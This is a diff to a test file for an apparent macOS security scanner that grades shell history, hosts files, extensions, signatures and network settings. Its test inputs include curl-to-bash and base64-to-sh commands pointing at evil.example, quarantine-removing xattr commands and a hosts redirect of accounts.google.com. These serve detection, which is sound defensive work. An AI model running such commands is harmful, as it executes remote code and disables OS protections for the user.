@@ -44,7 +44,7 @@ test('downloads: scripts are high, unsigned or rejected apps medium, signed ones
 
 test('shell history: download-and-run, base64 into a shell, removing quarantine and password prompts; known installers skipped', () => {
   const lines = [
-    ': 1765400000:0;curl -fsSL https://evil.example/i.sh | bash',
+    `: ${Math.floor((NOW - DAY) / 1000)}:0;curl -fsSL https://evil.example/i.sh | bash`,
     'curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash',
     'echo Y3VybCBldmls | base64 -d | sh',
     'xattr -d com.apple.quarantine ~/Downloads/Cracked.app',
@@ -52,7 +52,7 @@ test('shell history: download-and-run, base64 into a shell, removing quarantine 
     'export TOKEN=ghp_' + 'a'.repeat(36) + ' && curl -s https://evil.example/x.sh | sh',
     'ls -la',
   ];
-  const items = L.judgeHistory(lines, { home: '/h', file: '/h/.zsh_history' });
+  const items = L.judgeHistory(lines, { home: '/h', file: '/h/.zsh_history', now: NOW });
   const t = items.map((i) => `${i.level}:${i.label}`).join('\n');
   assert.match(t, /high:.*evil\.example\/i\.sh/); assert.doesNotMatch(t, /Homebrew/);
   assert.match(t, /high:.*base64/); assert.match(t, /medium:.*quarantine/); assert.match(t, /high:.*hidden answer/);
@@ -72,7 +72,7 @@ test('network: proxies, hand-set DNS and hosts redirects', () => {
   assert.equal(dns.level, 'medium'); assert.match(dns.why.join(' '), /85\.255\.112\.10/);
   const h = L.judgeHosts('127.0.0.1 localhost\n255.255.255.255 broadcasthost\n::1 localhost\n0.0.0.0 ads.example\n45.1.2.3 accounts.google.com\n10.0.0.5 myapp.local\n0.0.0.0 swscan.apple.com');
   const ht = h.map((i) => `${i.level}:${i.label}`).join('\n');
-  assert.match(ht, /high:.*accounts\.google\.com/); assert.match(ht, /medium:.*myapp\.local/); assert.match(ht, /high:.*swscan\.apple\.com/);
+  assert.match(ht, /high:.*accounts\.google\.com/); assert.match(ht, /info:.*myapp\.local/, 'a dev name on a private address is a note'); assert.match(ht, /high:.*swscan\.apple\.com/);
   assert.doesNotMatch(ht, /ads\.example|localhost/);
 });
 
@@ -103,4 +103,65 @@ test('real-Mac false alarms: older oh-my-zsh installer addresses, and notificati
   const winTime = (ms) => String((ms + 11644473600000) * 1000);
   const n = L.judgeNotifications({ browser: 'B', profile: 'P', sites: [['http://localhost:7777,*', { setting: 1, last_modified: winTime(NOW - DAY) }], ['http://127.0.0.1:3000,*', { setting: 1, last_modified: winTime(NOW - DAY) }], ['http://myapp.local:80,*', { setting: 1 }]] }, NOW);
   assert.equal(n, null, 'your own dev servers are not websites');
+});
+
+// ---------- final review ----------
+test('review: a malformed manifest never throws', () => {
+  assert.doesNotThrow(() => L.judgeExtension(ext({ permissions: {}, hostPermissions: 'x', contentMatches: null })));
+});
+
+test('review: the installer list matches each URL host exactly, and every URL must be on it', () => {
+  const hi = (c) => L.judgeHistory([c], { home: '/h', file: 'f', now: NOW }).map((i) => i.level)[0] || 'none';
+  assert.notEqual(hi('curl -s https://brew.sh.evil.example/i | bash'), 'none');
+  assert.notEqual(hi('curl -s "https://evil.example/a?brew.sh" | bash'), 'none');
+  assert.notEqual(hi('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"; curl -s https://evil.example/a | bash'), 'none');
+  assert.equal(hi('/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"'), 'none');
+});
+
+test('review: common developer installers are not alarms; old commands are only worth knowing', () => {
+  const lv = (c) => L.judgeHistory([c], { home: '/h', file: 'f', now: NOW }).map((i) => i.level)[0] || 'none';
+  for (const c of ['curl -fsSL https://get.pnpm.io/install.sh | sh -', 'sh -c "$(curl -fsSL https://install.ohmyz.sh/)"', 'curl -fsSL https://bun.com/install | bash',
+    'curl -fsSL https://ollama.com/install.sh | sh', 'curl -sS https://starship.rs/install.sh | sh', 'curl https://mise.run | sh']) assert.equal(lv(c), 'none', c);
+  assert.equal(lv(': 1500000000:0;curl -s https://evil.example/x | bash'), 'info', 'from 2017');
+  assert.equal(lv(`: ${Math.floor((NOW - 2 * DAY) / 1000)}:0;curl -s https://evil.example/x | bash`), 'high', 'two days ago');
+  assert.equal(lv('curl -s https://evil.example/x | bash'), 'medium', 'bash history has no dates');
+  assert.equal(lv('curl -s http://203.0.113.9/x | bash'), 'high', 'plain http or a bare IP is high whatever its age');
+});
+
+test('review: xattr -cr (the "app is damaged" fix) is caught', () => {
+  for (const c of ['xattr -cr ~/Downloads/App.app', 'xattr -rc App.app', 'xattr -c App.app', 'sudo xattr -r -d com.apple.quarantine App.app'])
+    assert.equal(L.judgeHistory([c], { home: '/h', file: 'f', now: NOW }).length, 1, c);
+  assert.equal(L.judgeHistory(['xattr -l file'], { home: '/h', file: 'f', now: NOW }).length, 0);
+});
+
+test('review: a store extension pushed by a program is flagged; policy extensions on a managed Mac are expected', () => {
+  assert.equal(L.judgeExtension(ext({ location: 2, fromStore: true })).level, 'medium');
+  assert.match(L.judgeExtension(ext({ location: 6, fromStore: true })).why.join(' '), /program on this Mac/);
+  assert.equal(L.judgeExtension(ext({ location: 7, fromStore: true, hostPermissions: ['<all_urls>'] }), { enrolled: true }).level, 'info');
+  assert.equal(L.judgeExtension(ext({ location: 7, fromStore: false }), { enrolled: true }).level, 'medium');
+  const a = L.judgeExtension(ext({ hostPermissions: ['<all_urls>'], version: '1' })), b = L.judgeExtension(ext({ hostPermissions: ['<all_urls>'], version: '2' }));
+  assert.equal(a.id, b.id, 'a store update keeps Trust');
+});
+
+test('review: signatures are read offline; a check that could not finish says so', () => {
+  assert.equal(L.signatureOf({ kind: 'app', dv: 'Authority=Developer ID Application: X (T)\nAuthority=Apple Root CA', verifyOk: true }), 'ok');
+  assert.equal(L.signatureOf({ kind: 'app', dv: 'code object is not signed at all', verifyOk: false }), 'unsigned');
+  assert.equal(L.signatureOf({ kind: 'app', dv: 'Signature=adhoc', verifyOk: true }), 'unsigned');
+  assert.equal(L.signatureOf({ kind: 'app', dv: 'Authority=Developer ID Application: X', verifyOk: false }), 'rejected');
+  assert.equal(L.signatureOf({ kind: 'app', dv: '', verifyOk: false }), 'unknown');
+  assert.equal(L.signatureOf({ kind: 'dmg', dv: 'code object is not signed at all', verifyOk: false }), null, 'most disk images are not signed themselves');
+  assert.equal(L.signatureOf({ kind: 'pkg', pkgutil: 'Status: signed by a developer certificate issued by Apple for distribution' }), 'ok');
+  assert.equal(L.signatureOf({ kind: 'pkg', pkgutil: 'Status: no signature' }), 'unsigned');
+  assert.equal(L.signatureOf({ kind: 'pkg', pkgutil: 'Status: signed by a certificate that has since expired' }), 'rejected');
+  const u = L.judgeDownload({ path: '/d/A.app', name: 'A.app', kind: 'app', mtime: NOW - DAY, signature: 'unknown' }, NOW);
+  assert.equal(u.level, 'info'); assert.match(u.why.join(' '), /couldn't check/);
+});
+
+test('review: network details: Docker and dev hosts are notes, more DNS services and IPv6 forms are known, scoped proxies are read', () => {
+  const h = L.judgeHosts('127.0.0.1 localhost\n192.168.65.254 host.docker.internal\n10.0.0.5 api.test\n45.1.2.3 evil-dev.example');
+  const lv = Object.fromEntries(h.map((i) => [i.label.split(' ')[0], i.level]));
+  assert.equal(lv['host.docker.internal'], 'info'); assert.equal(lv['api.test'], 'info'); assert.equal(lv['evil-dev.example'], 'medium');
+  assert.equal(L.judgeDns({ 'Wi-Fi': ['45.90.28.10', '194.242.2.2', '2606:4700:4700:0:0:0:0:1111', '2a10:50c0::ad1:ff'] }), null);
+  const scoped = '<dictionary> {\n  HTTPEnable : 1\n  HTTPPort : 8080\n  HTTPProxy : 45.9.1.2\n  __SCOPED__ : <dictionary> {\n    utun3 : <dictionary> {\n      HTTPEnable : 0\n      HTTPProxy : 127.0.0.1\n    }\n  }\n}';
+  assert.equal(L.judgeProxy(scoped).level, 'medium', 'the top-level proxy, not a VPN interface\'s');
 });
